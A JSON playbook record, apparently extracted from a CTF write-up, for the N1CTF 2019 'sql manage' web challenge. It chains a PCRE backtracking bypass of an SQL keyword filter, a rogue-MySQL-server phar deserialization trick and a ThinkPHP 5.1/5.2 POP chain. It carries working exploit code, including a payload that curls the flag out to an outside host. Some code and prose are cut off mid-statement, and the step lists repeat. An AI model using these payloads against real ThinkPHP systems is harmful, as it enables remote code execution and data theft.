@@ -1,0 +1,266 @@
+{
+  "id": "nu1lctf-n1ctf-2019-d9801ce29762",
+  "technique_id": "TECH-50942E7279439603",
+  "name": "sql manage",
+  "category": "web",
+  "schema_category": "web",
+  "subcategory": "path_traversal",
+  "platform": "N 1 CTF 2019",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "http",
+    "https",
+    "mysql"
+  ],
+  "technologies": [
+    "PHP",
+    "MySQL",
+    "Python"
+  ],
+  "description": "准备了好久的N1CTF终于结束了，师傅们都在很用心的出题和运维，然而还是出了不少事故，希望大佬们体谅一下orz! 膜@wonderkun师傅的非预期链（感觉大佬们都不想做我这道题，可能出的太烂了。） 这道题出题思路来自于TSec 2019 议题 PPT：Comprehensive analysis of the mysql client attack chain，但是核心还是tp5.2反序列化POP链挖掘(预期可以通杀5.1.x和5.2.x)。",
+  "concept": "准备了好久的N1CTF终于结束了，师傅们都在很用心的出题和运维，然而还是出了不少事故，希望大佬们体谅一下orz! 膜@wonderkun师傅的非预期链（感觉大佬们都不想做我这道题，可能出的太烂了。） 这道题出题思路来自于TSec 2019 议题 PPT：Comprehensive analysis of the mysql client attack chain，但是核心还是tp5.2反序列化POP链挖掘(预期可以通杀5.1.x和5.2.x)。",
+  "objective": "Reproduce the documented solution for sql manage and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "正则回溯",
+    "Mysql Phar反序列化",
+    "TP5.1.x-5.2.x反序列化POP链分析",
+    "sql_manage"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "model{...}"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "Nu1LCTF/n1ctf-2019",
+    "url": "https://github.com/Nu1LCTF/n1ctf-2019/blob/1e6876d34a3150e5a86d47447d7ce134001dd10e/WEB/sql_manage/README.md",
+    "author": "Nu1LCTF",
+    "license": "not stated",
+    "path": "WEB/sql_manage/README.md",
+    "commit": "1e6876d34a3150e5a86d47447d7ce134001dd10e",
+    "retrieved_at": "2026-11-26T15:32:54.164354+00:00",
+    "content_sha256": "f140734a7e767b67c6f4edf9f7f7ddf1284721d1289bacb53e875477b203efec",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "30e6567bd68e74afb4a4288b599965690b67c8f2aa89d93a671e21cb016a72f1",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 3,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/Nu1LCTF/n1ctf-2019/blob/1e6876d34a3150e5a86d47447d7ce134001dd10e/WEB/sql_manage/README.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/Nu1LCTF/n1ctf-2019/blob/1e6876d34a3150e5a86d47447d7ce134001dd10e/WEB/sql_manage/README.md"
+  ],
+  "source_repository": "Nu1LCTF/n1ctf-2019",
+  "author": "Nu1LCTF",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T15:32:54.164419+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "sql manage",
+      "general",
+      "N 1 CTF 2019"
+    ],
+    "services": [
+      "http",
+      "https",
+      "mysql"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "playbook",
+      "phase": "analysis",
+      "title": "正则回溯",
+      "action": "这个点p牛在codebreaking已经出过题了，没想到还是难到了一大堆人。具体可以看p牛的文章 https://www.leavesongs.com/PENETRATION/use-pcre-backtrack-limit-to-bypass-restrict.html 题目的正则",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "if(preg_match('/sleep|BENCHMARK|processlist|GET_LOCK|information_schema|into.+?outfile|into.+?dumpfile|\\/\\*.*\\*\\//is', $query)) {\n    die('Go out!!!');\n}",
+      "language": "php",
+      "tool": "",
+      "expected": "",
+      "next_step": "Mysql Phar反序列化",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "mysql-phar",
+      "phase": "analysis",
+      "title": "Mysql Phar反序列化",
+      "action": "很早之前@zsx师傅在文章Phar与Stream Wrapper造成PHP RCE的深入挖掘中提到了本地mysql LOAD DATA LOCAL INFILE可以触发phar反序列化。 这里提到了本地受限于这两个配置 这其实也就是用Rogue Mysql Server只能读到/tmp/目录下文件的原因。 另外mysql用户还需要拥有insert权限，否则会执行报错，因此在题目中直接执行LOAD DATA LOCAL INFILE去触发phar反序列化是不行的。 @LoRexxar'师傅在今年的Tsec上分享的议题https://paper.seebug.org/998/中提到了mysql客户端任意文件读取可以配合上面的trick来进行phar反序列化。因为其原理就是当Mysql Client向Rogue Mysql Server发送任意查询语句时，Rogue Mysql Server可以回复一个包含想要读取文件名的file-transfer请求，让Mysql Client执行LOAD DATA LOCAL INFILE语句把文件读取出来并发送给Rogue Mysql Server。此",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "[mysqld]\nlocal-infile=1\nsecure_file_priv=\"\"",
+      "next_step": "TP5.1.x-5.2.x反序列化POP链分析",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "tp5-1-x-5-2-x-pop",
+      "phase": "analysis",
+      "title": "TP5.1.x-5.2.x反序列化POP链分析",
+      "action": "因为Laravel的反序列化链实在太多了，而thinkphp的基本没有人提到过，只有前段时间的一篇文章挖掘暗藏ThinkPHP中的反序列利用链，所以我就尝试挖了一下tp5.1的。 原本想的是挖一条全新的链，但是仔细看了下发现入口点只能找到文章中提到的那个地方，所以就想着利用这个入口再挖一条，最后挖到了一条可以通杀tp5.1.x-5.2.x的，因为tp5.1的文章中已经公开了思路，所以这里就拿tp5.2出了题。 首先是入口点 think\\process\\pipes\\windows file_exists可以触发toString方法 全局搜索toString方法，跟进think\\model\\concern\\Conversion 查看其toJson方法,继续跟进toArray方法。 在这里文章用$relation->visible($name);来触发Request类的call方法，但是tp5.2中这个方法被删掉了。 我们来看一下getAttr方法 跟进getValue，漏洞点在这里。 我们依次回溯下$closure，$value，$this->data $closure = $this->",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "files = array($files);\n        }\n    }\n}\n\nnamespace think\\model\\concern {\n    trait Conversion\n    {\n        protected $append = array(\"Smi1e\" => \"1\");\n    }\n\n    trait Attribute\n    {\n        private $data;\n        private $withAttr = array(\"Smi1e\" => \"system\");\n\n        public function get($system)\n        {\n            $this->data = array(\"Smi1e\" => \"$system\");\n        }\n    }\n}\nnamespace think {\n    abstract class Model\n    {\n        use model\\concern\\Attribute;\n        use model\\concern\\Conversion;\n    }\n}\n\nnamespace think\\model{\n    use think\\Model;\n    class Pivot extends Model\n    {\n        public function __construct($system)\n        {\n            $this->get($system);\n        }\n    }\n}\n\nnamespace {\n    $Conver = new think\\model\\Pivot(\"curl http://vps/ -d '`tac /flag`';\");\n    $payload = new think\\process\\pipes\\Windows($Conver);\n    @unlink(\"phar.phar\");\n    $phar = new Phar(\"phar.phar\"); //后缀名必须为phar\n    $phar->startBuffering();\n    $phar->setStub(\"GIF89a\"); //设置stub\n    $phar->setMetadata($payload); //将自定义的meta-data存入manifest\n    $phar->addFromString(\"test.txt\", \"test\"); //添加要压缩的文件\n    //签名自动计算\n    $phar->stopBuffering();\n    echo urlencode(serialize($payload));\n}\n?>",
+      "language": "php",
+      "tool": "",
+      "expected": "",
+      "next_step": "sql_manage",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "sql-manage",
+      "phase": "analysis",
+      "title": "sql_manage",
+      "action": "首先在源码的配置文件中找到mysql的用户名和密码 查看可写目录 构造phar文件，使用正则回溯绕过限制写文件 使用这个项目https://github.com/Gifts/Rogue-MySql-Server 把文件名改为phar格式 host改为Rogue-MySql-Server地址，用户名密码随意。 服务端nc，然后执行任意sql语句触发phar反序列化即可收到flag。",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "if(preg_match('/sleep|BENCHMARK|processlist|GET_LOCK|information_schema|into.+?outfile|into.+?dumpfile|\\/\\*.*\\*\\//is', $query)) {\n        die('Go out!!!');\n }",
+      "language": "php",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "sql-manage-command-2",
+      "phase": "analysis",
+      "title": "sql_manage (command 2)",
+      "action": "首先在源码的配置文件中找到mysql的用户名和密码 查看可写目录 构造phar文件，使用正则回溯绕过限制写文件 使用这个项目https://github.com/Gifts/Rogue-MySql-Server 把文件名改为phar格式 host改为Rogue-MySql-Server地址，用户名密码随意。 服务端nc，然后执行任意sql语句触发phar反序列化即可收到flag。",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#coding=utf-8\nimport requests\nurl = \"http://{target_ip}:8001/query\"\na = 'a'*1000000\ndata = {\n    \"query\": \"select 0x123456 into/*{}*/dumpfile '/tmp/smi1e123.phar';\".format(a),\n    \"code\": \"nuk9\"\n}\ncookie = {\n    \"PHPSESSID\":\"ik01ngjcquttltalvf7vk6aqap\"\n}\n\nprint(requests.post(url=url,data=data,cookies=cookie).text)",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "playbook",
+      "phase": "analysis",
+      "title": "正则回溯",
+      "action": "这个点p牛在codebreaking已经出过题了，没想到还是难到了一大堆人。具体可以看p牛的文章 https://www.leavesongs.com/PENETRATION/use-pcre-backtrack-limit-to-bypass-restrict.html 题目的正则",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "if(preg_match('/sleep|BENCHMARK|processlist|GET_LOCK|information_schema|into.+?outfile|into.+?dumpfile|\\/\\*.*\\*\\//is', $query)) {\n    die('Go out!!!');\n}",
+      "language": "php",
+      "tool": "",
+      "expected": "",
+      "next_step": "Mysql Phar反序列化",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "mysql-phar",
+      "phase": "analysis",
+      "title": "Mysql Phar反序列化",
+      "action": "很早之前@zsx师傅在文章Phar与Stream Wrapper造成PHP RCE的深入挖掘中提到了本地mysql LOAD DATA LOCAL INFILE可以触发phar反序列化。 这里提到了本地受限于这两个配置 这其实也就是用Rogue Mysql Server只能读到/tmp/目录下文件的原因。 另外mysql用户还需要拥有insert权限，否则会执行报错，因此在题目中直接执行LOAD DATA LOCAL INFILE去触发phar反序列化是不行的。 @LoRexxar'师傅在今年的Tsec上分享的议题https://paper.seebug.org/998/中提到了mysql客户端任意文件读取可以配合上面的trick来进行phar反序列化。因为其原理就是当Mysql Client向Rogue Mysql Server发送任意查询语句时，Rogue Mysql Server可以回复一个包含想要读取文件名的file-transfer请求，让Mysql Client执行LOAD DATA LOCAL INFILE语句把文件读取出来并发送给Rogue Mysql Server。此",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "[mysqld]\nlocal-infile=1\nsecure_file_priv=\"\"",
+      "next_step": "TP5.1.x-5.2.x反序列化POP链分析",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "tp5-1-x-5-2-x-pop",
+      "phase": "analysis",
+      "title": "TP5.1.x-5.2.x反序列化POP链分析",
+      "action": "因为Laravel的反序列化链实在太多了，而thinkphp的基本没有人提到过，只有前段时间的一篇文章挖掘暗藏ThinkPHP中的反序列利用链，所以我就尝试挖了一下tp5.1的。 原本想的是挖一条全新的链，但是仔细看了下发现入口点只能找到文章中提到的那个地方，所以就想着利用这个入口再挖一条，最后挖到了一条可以通杀tp5.1.x-5.2.x的，因为tp5.1的文章中已经公开了思路，所以这里就拿tp5.2出了题。 首先是入口点 think\\process\\pipes\\windows file_exists可以触发toString方法 全局搜索toString方法，跟进think\\model\\concern\\Conversion 查看其toJson方法,继续跟进toArray方法。 在这里文章用$relation->visible($name);来触发Request类的call方法，但是tp5.2中这个方法被删掉了。 我们来看一下getAttr方法 跟进getValue，漏洞点在这里。 我们依次回溯下$closure，$value，$this->data $closure = $this->",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "files = array($files);\n        }\n    }\n}\n\nnamespace think\\model\\concern {\n    trait Conversion\n    {\n        protected $append = array(\"Smi1e\" => \"1\");\n    }\n\n    trait Attribute\n    {\n        private $data;\n        private $withAttr = array(\"Smi1e\" => \"system\");\n\n        public function get($system)\n        {\n            $this->data = array(\"Smi1e\" => \"$system\");\n        }\n    }\n}\nnamespace think {\n    abstract class Model\n    {\n        use model\\concern\\Attribute;\n        use model\\concern\\Conversion;\n    }\n}\n\nnamespace think\\model{\n    use think\\Model;\n    class Pivot extends Model\n    {\n        public function __construct($system)\n        {\n            $this->get($system);\n        }\n    }\n}\n\nnamespace {\n    $Conver = new think\\model\\Pivot(\"curl http://vps/ -d '`tac /flag`';\");\n    $payload = new think\\process\\pipes\\Windows($Conver);\n    @unlink(\"phar.phar\");\n    $phar = new Phar(\"phar.phar\"); //后缀名必须为phar\n    $phar->startBuffering();\n    $phar->setStub(\"GIF89a\"); //设置stub\n    $phar->setMetadata($payload); //将自定义的meta-data存入manifest\n    $phar->addFromString(\"test.txt\", \"test\"); //添加要压缩的文件\n    //签名自动计算\n    $phar->stopBuffering();\n    echo urlencode(serialize($payload));\n}\n?>",
+      "language": "php",
+      "tool": "",
+      "expected": "",
+      "next_step": "sql_manage",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "sql-manage",
+      "phase": "analysis",
+      "title": "sql_manage",
+      "action": "首先在源码的配置文件中找到mysql的用户名和密码 查看可写目录 构造phar文件，使用正则回溯绕过限制写文件 使用这个项目https://github.com/Gifts/Rogue-MySql-Server 把文件名改为phar格式 host改为Rogue-MySql-Server地址，用户名密码随意。 服务端nc，然后执行任意sql语句触发phar反序列化即可收到flag。",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "if(preg_match('/sleep|BENCHMARK|processlist|GET_LOCK|information_schema|into.+?outfile|into.+?dumpfile|\\/\\*.*\\*\\//is', $query)) {\n        die('Go out!!!');\n }",
+      "language": "php",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "sql-manage-command-2",
+      "phase": "analysis",
+      "title": "sql_manage (command 2)",
+      "action": "首先在源码的配置文件中找到mysql的用户名和密码 查看可写目录 构造phar文件，使用正则回溯绕过限制写文件 使用这个项目https://github.com/Gifts/Rogue-MySql-Server 把文件名改为phar格式 host改为Rogue-MySql-Server地址，用户名密码随意。 服务端nc，然后执行任意sql语句触发phar反序列化即可收到flag。",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#coding=utf-8\nimport requests\nurl = \"http://{target_ip}:8001/query\"\na = 'a'*1000000\ndata = {\n    \"query\": \"select 0x123456 into/*{}*/dumpfile '/tmp/smi1e123.phar';\".format(a),\n    \"code\": \"nuk9\"\n}\ncookie = {\n    \"PHPSESSID\":\"ik01ngjcquttltalvf7vk6aqap\"\n}\n\nprint(requests.post(url=url,data=data,cookies=cookie).text)",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "curl",
+    "python",
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T15:32:54.975348+00:00",
+  "updated_at": "2026-11-29T12:11:29+00:00"
+}
